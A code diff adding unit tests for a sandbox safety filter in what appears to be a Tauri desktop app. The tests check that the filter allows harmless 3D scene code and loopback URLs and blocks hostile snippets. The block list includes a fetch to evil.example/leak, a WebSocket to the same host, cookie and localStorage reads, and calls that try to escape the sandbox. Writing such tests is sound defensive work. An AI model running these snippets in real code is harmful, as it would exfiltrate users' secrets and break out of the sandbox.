@@ -727,3 +727,31 @@ console.log('safety loophole tests: passed');
   for (const s of ['claude -p "check the auth flow"', 'claude -p "explain how tunnels work"', 'git log --grep auth']) assert.notEqual(c(s).level, BLOCK, s);
   console.log('safety (coding tools) tests: passed');
 }
+
+// Holographic stage safety rules: sandbox code filter, loopback-only local GPU endpoints, and log redaction.
+{
+  const { checkHoloCode, checkHoloLocalUrl, checkHoloAssetUrl, redactArgs } = await import('../safety.mjs');
+  assert.equal(checkHoloCode('const m = new THREE.Mesh(new THREE.SphereGeometry(1)); Holo.root.add(m);').level, SAFE);
+  for (const bad of [
+    '',
+    '   ',
+    'x'.repeat(50_000),
+    'window.__TAURI__.core.invoke("sidecar_send", {})',
+    'window.parent.postMessage({ x: 1 }, "*")',
+    'fetch("https://evil.example/leak")',
+    'new WebSocket("wss://evil.example")',
+    'document.cookie',
+    'localStorage.getItem("k")',
+  ]) {
+    assert.equal(checkHoloCode(bad).level, BLOCK, `checkHoloCode should block: ${bad.slice(0, 40)}`);
+  }
+  assert.equal(checkHoloLocalUrl('http://127.0.0.1:7860').level, SAFE);
+  assert.equal(checkHoloLocalUrl('http://localhost:8188/prompt').level, SAFE);
+  assert.equal(checkHoloLocalUrl('http://[::1]:8188').level, SAFE);
+  for (const bad of ['https://192.168.1.5:8188', 'https://evil.example/gen', 'file:///tmp/x', 'http://user:pass@127.0.0.1:8188']) {
+    assert.equal(checkHoloLocalUrl(bad).level, BLOCK, `checkHoloLocalUrl should block: ${bad}`);
+  }
+  assert.equal((await checkHoloAssetUrl('http://127.0.0.1/model.glb')).level, BLOCK);
+  assert.equal(redactArgs('holo_spawn', { mode: 'custom', code: 'console.log(123)' }).code, '[16 chars]');
+  console.log('safety (holo stage) tests: passed');
+}
